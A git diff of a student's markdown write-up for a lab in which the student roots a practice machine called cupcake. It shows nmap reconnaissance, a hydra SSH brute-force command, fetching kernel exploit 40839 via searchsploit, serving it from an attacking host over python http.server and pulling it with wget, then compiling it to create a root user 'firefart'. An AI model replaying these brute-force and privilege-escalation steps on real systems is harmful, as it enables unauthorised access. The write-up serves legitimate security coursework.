@@ -1,12 +1,9 @@
 ## Introduction
 For this week there was only one activity to exploit the machine called cupcake and eventually gain root access. 
 
-
-Need to cover:
-- The generation of a list of passwords and subsequent ssh bruteforce
-- Transfer of files using python and wget
-- Compiling and running a privilege escalation exploit (It can be different than the demo!)
-
+Table of contents: 
+- Active Recon - Host discovery
+- nmaptocsv
 
 ## Active Recon - Host discovery
 
@@ -32,6 +29,9 @@ Another quick nmap scan was ran and and the results were sent to the file `10.0.
 ```
 sudo nmap -Pn -sV --top-ports=100 -oG 10.0.5.23.txt 10.0.5.23
 ```
+
+
+## nmaptocsv
  
 Then the nmap results were converted to csv format with the nmaptocsv command. This command the input file was specified to be `10.0.5.23.txt` and the delimiter was set on the `,` character. 
 ```
@@ -116,7 +116,7 @@ hydra -l samwise -p passwords.txt 10.0.5.23 -t 4 ssh
 
 ## Privilege Escalation to Root 
 
-The samwise account can now be easily sshed into and next is to escalate to root privileges. For this method of privilege escalation it followed the video spoiler which utilizes ___.
+The samwise account can now be easily sshed into and next is to escalate to root privileges. For this method of privilege escalation it followed the video spoiler which utilizes an exploit from searchsploit which added a new user with admin privileges.
 
 searchsploit was used to see all the current exploits for the current kernel release of the target. 
 ```
@@ -127,7 +127,7 @@ searchsploit Linux kernel 2.6
 
 The exploit used was 4039 and it was pulled down with the command
 ```
-searchploit -m 40839
+searchsploit -m 40839
 ```
 ![40839](https://user-images.githubusercontent.com/61421800/135517812-baafceb4-cc49-49f4-bd2c-3374aecc9e57.PNG)
 
@@ -140,8 +140,20 @@ python3 -m http.server 8086
 ![host-websever](https://user-images.githubusercontent.com/61421800/135518441-0f12959b-b256-4513-aeae-0db785a6ba03.PNG)
 
 
-Then while in the samwise account 
+Then while in the samwise account the exploit file was downloaded with the wget command
+
+```
+wget 10.0.99.106:8086/40839.c -o cow  
+```
+Then gcc is used to run the exploit on the machine. 
+```
+gcc 40839.c -o cow -lpthread -lcrypt
+```
+Then when prompted enter a password. This password is for the new user created called `firefart`. This `firefart` user is apart of the root user and now I effectively have root access.
+
+![firefart](https://user-images.githubusercontent.com/61421800/135554550-680b966a-6a2c-4280-9e58-0945856a72b4.PNG)
+
+
 ## Reflection
 
-One of the biggest hurdles in this lab was when 
-Also when doing the documentation process for some reason the hydra command would not work, but the samwisethebrave password did work for actually sshing into 10.0.5.23. Another general reflection was that during the lab when everyone was actually at the point of privilage escalation via the method shown in the video I had to wait for everyone else to finish  
+One of the biggest hurdles in this lab was when everyone got to the actual privilege escalation section and followed the video which required for the `/etc/passwd` file to be edited but this caused issues where only one person could be working on the exploitation so I had to wait for everyone else to do the activity before exploiting cupcake. As for what I didn't get the first time I didn't know that for checking what specific release of CentOS the machine used that I could use the centos vault as I didn't know that even existed. Also I had some trouble using the shell-shock exploit to run commands to find out the kernel version, and running commands. I had to figure out that to invoke the `ifconfig` command I had to specify the path which was `/sbin/ifconfig`. It also didn't help that for all the exploiting I used nmap which was very slow instead of using curl to get the same results which would have been faster.
